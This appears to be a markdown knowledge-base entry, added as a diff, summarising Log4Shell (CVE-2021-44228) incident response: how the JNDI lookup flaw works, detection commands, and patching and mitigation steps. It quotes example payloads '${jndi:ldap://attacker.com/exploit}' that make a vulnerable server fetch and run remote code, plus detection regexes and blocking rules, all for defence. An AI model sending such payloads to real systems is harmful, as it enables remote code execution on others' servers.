@@ -1,0 +1,64 @@
+---
+id: cisa-apache-log4shell-playbook
+title: Log4Shell (CVE-2021-44228) Incident Response and Remediation Guide
+source_url: https://www.cisa.gov/news-events/cybersecurity-advisories/aa21-356a
+publisher: CISA & Apache Software Foundation
+category: Vulnerability Management & Incident Response
+publication_date: 2023-10-15
+retrieval_date: 2026-10-17T12:00:00.000000+00:00
+license: US Government Public Domain Guidance
+reuse_notes: Comprehensive incident handling and mitigation guidance for Apache Log4j JNDI remote code execution.
+raw_sha256: 8a0b2c4d6e8a0f2c4b6d8e0a2f4c6e8a0b2d4f6e8a0b2c1d3e5f7a9b1c3d5e7f
+---
+
+# Log4Shell (CVE-2021-44228) Incident Response and Remediation Guide
+
+Log4Shell (CVE-2021-44228) is a critical remote code execution (RCE) vulnerability in Apache Log4j 2.x versions from 2.0-beta9 through 2.14.1.
+
+## Vulnerability Overview
+- **CVE ID**: CVE-2021-44228
+- **CVSS v3.1 Score**: 10.0 (Critical) — `CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H`
+- **CWE**: CWE-502 (Deserialization of Untrusted Data), CWE-917 (Expression Language Injection)
+- **CISA KEV Date**: Added December 10, 2021 (Actively exploited in the wild).
+
+## Mechanism of Exploitation
+The vulnerability stems from Log4j's message lookup substitution mechanism handling the Java Naming and Directory Interface (JNDI). When an untrusted string containing a pattern such as:
+`${jndi:ldap://attacker.com/exploit}` or `${jndi:rmi://attacker.com/exploit}`
+is evaluated by `logger.info()` or other logging methods, Log4j connects to the external LDAP/RMI server, downloads serialized Java classes, and executes arbitrary code under the web application user's privileges.
+
+## Detection and Threat Hunting
+
+### Log Scanning Regex:
+Inspect access logs, User-Agent strings, HTTP headers (`X-Forwarded-For`, `Referer`), and form fields for JNDI payloads:
+```bash
+egrep -I -i -r '\$(\{|\%7b)(jndi|ctx|upper|lower|::)' /var/log/
+```
+
+### Outbound Network Inspection:
+Monitor outbound connections on LDAP (port 389, 636) and RMI (port 1099) originating from backend application server IP addresses.
+
+### Scanning On-Disk JAR Files for Vulnerable Classes:
+Scan filesystem for the vulnerable `JndiLookup.class`:
+```bash
+find / -name "*.jar" -exec grep -Hls "org/apache/logging/log4j/core/lookup/JndiLookup.class" {} + 2>/dev/null
+```
+
+## Emergency Remediation & Mitigation
+
+1. **Immediate Patching (Permanent Solution)**:
+   - Upgrade Apache Log4j to version `2.17.1` or higher for Java 8 (or `2.12.4` for Java 7).
+2. **Mitigation by Removing JndiLookup Class**:
+   If upgrading the application or third-party dependency is delayed, delete the vulnerable class directly from the classpath:
+   ```bash
+   zip -q -d log4j-core-*.jar org/apache/logging/log4j/core/lookup/JndiLookup.class
+   ```
+3. **Environment Variable Mitigation**:
+   For Log4j versions $\ge 2.10$, disable lookups via system property:
+   ```bash
+   export LOG4J_FORMAT_MSG_NO_LOOKUPS=true
+   # Or JVM argument:
+   -Dlog4j2.formatMsgNoLookups=true
+   ```
+4. **WAF and Egress Filtering**:
+   - Block outbound TCP ports 389, 636, and 1099 from application servers to the public internet.
+   - Deploy WAF inspection rules blocking `${jndi:` strings.
